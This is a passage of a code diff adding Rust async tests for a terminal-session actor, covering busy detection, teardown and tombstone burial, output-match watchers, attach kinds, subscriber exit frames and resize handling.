+            .send(PaneEvent::Output(0, b"working".to_vec()))
+            .await
+            .expect("actor accepts output");
+        // The actor's select is unbiased across the pane and message channels,
+        // so a probe sent right behind the output can be served first. Wait
+        // (bounded) for the output to land instead of racing it.
+        let deadline = tokio::time::Instant::now() + std::time::Duration::from_secs(2);
+        while probe(&h).await.state != PaneAgentState::Working {
+            assert!(
+                tokio::time::Instant::now() < deadline,
+                "output never moved the pane to Working"
+            );
+            tokio::time::sleep(std::time::Duration::from_millis(5)).await;
+        }
+        h.msg_tx
+            .send(SessionMsg::Stdin(b"\n".to_vec()))
+            .await
+            .expect("actor accepts input");
+
+        for _ in 0..12 {
+            let (reply, response) = oneshot::channel();
+            h.msg_tx
+                .send(SessionMsg::Snapshot { reply })
+                .await
+                .expect("actor accepts snapshot");
+            response.await.expect("snapshot reply");
+            tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+        }
+
+        assert_eq!(probe(&h).await.state, PaneAgentState::Done);
+        h.msg_tx
+            .send(SessionMsg::Kill)
+            .await
+            .expect("actor accepts kill");
     }
 
     /// Register an output matcher, returning its reply channel unawaited.
@@ -2778,8 +4662,11 @@ mod tests {
             "a session that has produced no output has never been busy"
         );
 
-        // Produce output; the session becomes busy and stays flagged.
-        let h2 = spawn_actor_as("echo working; sleep 30", None, "claude");
+        // Produce output; the session becomes busy and stays flagged. THE-3555:
+        // output inside the spawn grace is startup noise, so disable the grace.
+        let mut cfg = Config::default();
+        cfg.activity.spawn_grace_secs = 0.0;
+        let h2 = spawn_actor_cfg("echo working; sleep 30", None, "claude", cfg);
         let deadline = std::time::Instant::now() + std::time::Duration::from_secs(10);
         let mut ever = false;
         while std::time::Instant::now() < deadline && !ever {
@@ -2826,6 +4713,240 @@ mod tests {
             outcome.is_err(),
             "the sender is dropped, so the waiter sees a closed channel, not a match"
         );
+    }
+
+    /// THE-3427: a `wait --until match:` registered while the actor tears down
+    /// (queued behind the exit, so the run loop never sees it) must not be
+    /// released before the tombstone is buried — its waiter reads the exit
+    /// code from the tombstone the instant its reply channel closes.
+    ///
+    /// The test holds the graveyard lock, so the actor cannot bury the corpse
+    /// until it lets go: a waiter released while the lock is held is exactly
+    /// the waiter that would have found no tombstone.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_watch_queued_during_teardown_is_released_only_after_burial() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            mut harness,
+        } = build_actor_cfg("exit 23", None, "sh", Config::default());
+        let (at_burial_tx, at_burial_rx) = oneshot::channel();
+        let (release_tx, release_rx) = oneshot::channel();
+        actor.test_burial_gate = Some((at_burial_tx, release_rx));
+        tokio::spawn(actor.run(pane_rx, msg_rx));
+        tokio::time::timeout(std::time::Duration::from_secs(5), at_burial_rx)
+            .await
+            .expect("teardown reaches tombstone insertion")
+            .expect("burial gate is signalled");
+
+        // The actor is now stopped at tombstone insertion. Queue the request
+        // after the actor has left its main loop, where only the exit drain can
+        // release it.
+        let (reply, mut waiter) = oneshot::channel();
+        harness
+            .msg_tx
+            .send(SessionMsg::WatchOutput {
+                re: Box::new(regex::Regex::new("NEVER-APPEARS").expect("valid pattern")),
+                reply,
+            })
+            .await
+            .expect("mailbox remains open until the exit drain");
+        assert!(
+            matches!(waiter.try_recv(), Err(oneshot::error::TryRecvError::Empty)),
+            "the queued waiter stays pending while teardown is held at burial"
+        );
+
+        release_tx.send(()).expect("teardown gate is waiting");
+        assert!(
+            tokio::time::timeout(std::time::Duration::from_secs(5), waiter)
+                .await
+                .expect("the exit drain releases the queued request")
+                .is_err(),
+            "the matcher sender closes without a match"
+        );
+        assert_eq!(
+            harness
+                .tombs
+                .lock()
+                .await
+                .get("s1", now_ms())
+                .map(|t| t.exit_code),
+            Some(Some(23)),
+            "the released waiter can read the tombstone's nonzero exit status"
+        );
+        await_session_exit(&mut harness).await;
+    }
+
+    /// THE-3427: output-match registration considers the whole retained
+    /// scrollback ring, not just a snapshot-sized tail of it.
+    #[tokio::test]
+    async fn output_match_registration_scans_the_whole_retained_ring() {
+        let BuiltActor { mut actor, .. } = build_actor_cfg("cat", None, "sh", Config::default());
+        let mut partial = Vec::new();
+        let mut stripper = AnsiStripper::default();
+        feed_bytes_to_history(
+            b"OLD-MARKER\n",
+            &mut actor.history,
+            &mut partial,
+            &mut stripper,
+        );
+        for i in 0..3_000 {
+            feed_bytes_to_history(
+                format!("filler {i}\n").as_bytes(),
+                &mut actor.history,
+                &mut partial,
+                &mut stripper,
+            );
+        }
+        assert!(
+            actor.history.len() > 3_000,
+            "the marker is still inside the retained ring"
+        );
+        let (reply, mut waiter) = oneshot::channel();
+        actor.on_watch(
+            regex::Regex::new("OLD-MARKER").expect("valid pattern"),
+            reply,
+        );
+        assert!(
+            waiter.try_recv().is_ok(),
+            "a line 3,000 lines back but still retained must satisfy the wait at registration"
+        );
+        assert!(
+            actor.matchers.is_empty(),
+            "a satisfied wait is not registered"
+        );
+    }
+
+    /// THE-3427: an observer attach (an events tail, an `attach --wait`
+    /// watcher) solicits no repaint, so it must not stamp the echo suppressor —
+    /// genuine agent output right after it is still work. An interactive
+    /// attach still does (its scrollback replay is solicited).
+    #[tokio::test]
+    async fn observer_attach_does_not_suppress_busy_detection() {
+        fn busy_after_attach(kind: AttachKind) -> bool {
+            let BuiltActor { mut actor, .. } =
+                build_actor_cfg("cat", None, "claude", Config::default());
+            // Past the spawn grace, so output can read as busy at all.
+            actor.activity = SessionActivity::new(unix_now_secs() - 3_600.0);
+            let _reply = actor
+                .on_attach(
+                    thegn_svc::control::LOCAL_PRINCIPAL.into(),
+                    "watcher".into(),
+                    kind,
+                    24,
+                    80,
+                    false,
+                )
+                .expect("attach succeeds");
+            let now = unix_now_secs();
+            actor.activity.note_output(now);
+            actor.activity.observe(
+                Observation {
+                    now,
+                    agent: Agentness::Present,
+                    cpu_busy: false,
+                },
+                &actor.cfg.activity,
+            );
+            actor.activity.ever_busy()
+        }
+        assert!(
+            busy_after_attach(AttachKind::Observer),
+            "output after an observer attach is agent work"
+        );
+        assert!(
+            !busy_after_attach(AttachKind::Interactive),
+            "output after an interactive attach is the solicited replay"
+        );
+    }
+
+    /// THE-3427: two raises in quick succession spawn two blocking writes that
+    /// may run out of order. The superseded raise must not replace the newer
+    /// audit row, while an answered (lowered) hand still records its ask.
+    #[test]
+    fn a_superseded_raise_does_not_replace_the_newer_audit_row() {
+        use std::sync::atomic::AtomicU64;
+        use thegn_core::store::NotificationStore;
+        let write = |body: &str, stamp: u64| AttentionWrite {
+            session: "s1".into(),
+            worktree: "/wt/a".into(),
+            title: String::new(),
+            body: body.into(),
+            message: body.into(),
+            inbox_row: true,
+            gen_at_raise: stamp,
+            raise_seq: stamp,
+        };
+        let messages = |db: &thegn_core::db::Db| {
+            db.get_all_notifications(usize::MAX)
+                .unwrap_or_default()
+                .into_iter()
+                .map(|n| n.message)
+                .collect::<Vec<_>>()
+        };
+
+        let db = thegn_core::db::Db::open_memory().expect("in-memory db");
+        let attention_gen = AtomicU64::new(2);
+        let raise_seq = AtomicU64::new(2);
+        // The later raise's task wins the race to the lock...
+        persist_attention(&db, &write("second", 2), &attention_gen, &raise_seq);
+        // ...and the earlier one runs after it.
+        persist_attention(&db, &write("first", 1), &attention_gen, &raise_seq);
+        assert_eq!(
+            messages(&db),
+            vec!["second".to_string()],
+            "the inbox keeps the newer ask"
+        );
+
+        // A hand answered before its task ran (the generation moved on, the
+        // raise sequence did not) still leaves its audit row.
+        let db = thegn_core::db::Db::open_memory().expect("in-memory db");
+        let attention_gen = AtomicU64::new(2);
+        let raise_seq = AtomicU64::new(1);
+        persist_attention(&db, &write("answered", 1), &attention_gen, &raise_seq);
+        assert_eq!(messages(&db), vec!["answered".to_string()]);
+    }
+
+    /// THE-3427: a subscriber whose channel is full when the session dies
+    /// still receives `SessionExit` before its stream ends, so it can tell an
+    /// exit from a lost connection.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_lagged_subscriber_still_receives_the_exit_frame() {
+        let BuiltActor {
+            mut actor, harness, ..
+        } = build_actor_cfg("cat", Some(2), "sh", Config::default());
+        let mut r = actor
+            .on_attach(
+                thegn_svc::control::LOCAL_PRINCIPAL.into(),
+                "slow".into(),
+                AttachKind::Interactive,
+                24,
+                80,
+                false,
+            )
+            .expect("attach succeeds");
+        for payload in [b"first\n".as_slice(), b"second\n".as_slice()] {
+            actor.on_output(payload);
+        }
+        assert_eq!(
+            actor.subs[0].tx.capacity(),
+            EXIT_CHANNEL_RESERVE,
+            "the payload queue is full while one terminal slot remains"
+        );
+        actor.deliver_exit_to_subscribers(&EventFrame::SessionExit {
+            session: "s1".into(),
+            code: Some(7),
+        });
+        let mut last = None;
+        while let Some(frame) = r.frames.recv().await {
+            last = Some(frame);
+        }
+        assert!(
+            matches!(last, Some(EventFrame::SessionExit { ref session, code: Some(7) }) if session == "s1"),
+            "the lagged subscriber's last frame is the exit, got {last:?}"
+        );
+        drop(harness);
     }
 
     /// `OSC 9` is the agent saying "I need you" — the one signal that
@@ -3756,5 +5877,147 @@ mod tests {
         assert_eq!(live.lock().unwrap().last_output_unix_secs, None);
         record_last_output(&live, 1234);
         assert_eq!(live.lock().unwrap().last_output_unix_secs, Some(1234));
+    }
+
+    /// Tear a test actor down (its mailbox may already be closed) and wait for
+    /// the exit frame, so no `cat` child outlives the test.
+    async fn run_to_exit(
+        actor: SessionActor,
+        pane_rx: mpsc::Receiver<PaneEvent>,
+        msg_rx: mpsc::Receiver<SessionMsg>,
+        harness: &mut Harness,
+    ) {
+        // best-effort: a mailbox the test already drained is closed.
+        let _ = harness.msg_tx.try_send(SessionMsg::Kill);
+        tokio::spawn(actor.run(pane_rx, msg_rx));
+        tokio::time::timeout(std::time::Duration::from_secs(5), async {
+            loop {
+                if matches!(harness.feed.recv().await, Ok(frame) if matches!(frame.as_ref(), EventFrame::SessionExit { session, .. } if session == "s1")) {
+                    break;
+                }
+            }
+        })
+        .await
+        .expect("actor tears down after test");
+    }
+
+    /// Zero is "no size" on the control API: an interactive attach (or a
+    /// resize) that reports a zero axis keeps the current one instead of
+    /// shrinking the PTY and the authoritative grid to nothing.
+    #[tokio::test]
+    async fn zero_geometry_keeps_the_current_size() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            mut harness,
+        } = build_actor_cfg("cat", None, "sh", Config::default());
+        let reply = actor
+            .on_attach(
+                thegn_svc::control::LOCAL_PRINCIPAL.into(),
+                "c1".into(),
+                AttachKind::Interactive,
+                0,
+                0,
+                false,
+            )
+            .expect("attach");
+        assert_eq!(actor.emulator.size(), (24, 80), "0x0 attach is no size");
+        let pty = actor.pty.master.get_size().expect("pty size");
+        assert_eq!((pty.rows, pty.cols), (24, 80), "child winsize untouched");
+        assert!(
+            matches!(
+                &reply.snapshot,
+                EventFrame::PaneSnapshot {
+                    rows: 24,
+                    cols: 80,
+                    ..
+                }
+            ),
+            "snapshot keeps the current geometry"
+        );
+
+        actor.on_resize(0, 100);
+        assert_eq!(actor.emulator.size(), (24, 100), "zero rows keeps rows");
+        actor.on_resize(30, 0);
+        assert_eq!(actor.emulator.size(), (30, 100), "zero cols keeps cols");
+        let live = {
+            let live = actor.live.lock().unwrap();
+            (live.rows, live.cols)
+        };
+        assert_eq!(live, (30, 100));
+        drop(reply);
+        run_to_exit(actor, pane_rx, msg_rx, &mut harness).await;
+    }
+
+    /// A `wait --until match:` that timed out must not leave its matcher
+    /// behind on a session that never prints again.
+    #[tokio::test]
+    async fn abandoned_matchers_are_pruned_without_output() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            mut harness,
+        } = build_actor_cfg("cat", None, "sh", Config::default());
+        let re = regex::Regex::new("never-printed").unwrap();
+        for _ in 0..50 {
+            let (tx, rx) = oneshot::channel();
+            actor.on_watch(re.clone(), tx);
+            drop(rx); // the waiter timed out
+        }
+        let (tx, _rx) = oneshot::channel();
+        actor.on_watch(re, tx);
+        assert_eq!(
+            actor.matchers.len(),
+            1,
+            "only the live waiter's matcher is retained"
+        );
+        run_to_exit(actor, pane_rx, msg_rx, &mut harness).await;
+    }
+
+    /// Requests queued while the session tears down are answered, not
+    /// dropped: a dropped reply reads as not-found at the service.
+    #[tokio::test]
+    async fn snapshot_and_attach_queued_during_teardown_are_answered() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            mut msg_rx,
+            mut harness,
+        } = build_actor_cfg("cat", None, "sh", Config::default());
+        actor.on_output(b"last words\r\n");
+        let (snap_tx, snap_rx) = oneshot::channel();
+        harness
+            .msg_tx
+            .send(SessionMsg::Snapshot { reply: snap_tx })
+            .await
+            .expect("queue snapshot");
+        let (attach_tx, attach_rx) = oneshot::channel();
+        harness
+            .msg_tx
+            .send(SessionMsg::Attach {
+                principal: thegn_svc::control::LOCAL_PRINCIPAL.into(),
+                client_id: "late".into(),
+                kind: AttachKind::Interactive,
+                rows: 24,
+                cols: 80,
+                history: true,
+                reply: attach_tx,
+            })
+            .await
+            .expect("queue attach");
+
+        let final_screen = actor.snapshot_frame_with(TOMBSTONE_HISTORY_LINES);
+        actor.drain_mailbox_after_exit(&mut msg_rx, &final_screen);
+
+        let frame = snap_rx.await.expect("queued snapshot is answered");
+        let (_, text) = snapshot_parts(&frame);
+        assert!(text.contains("last words"), "final screen: {text:?}");
+        assert!(matches!(
+            attach_rx.await.expect("queued attach is answered"),
+            Err(ControlError::Conflict(_))
+        ));
+        run_to_exit(actor, pane_rx, msg_rx, &mut harness).await;
     }
 }
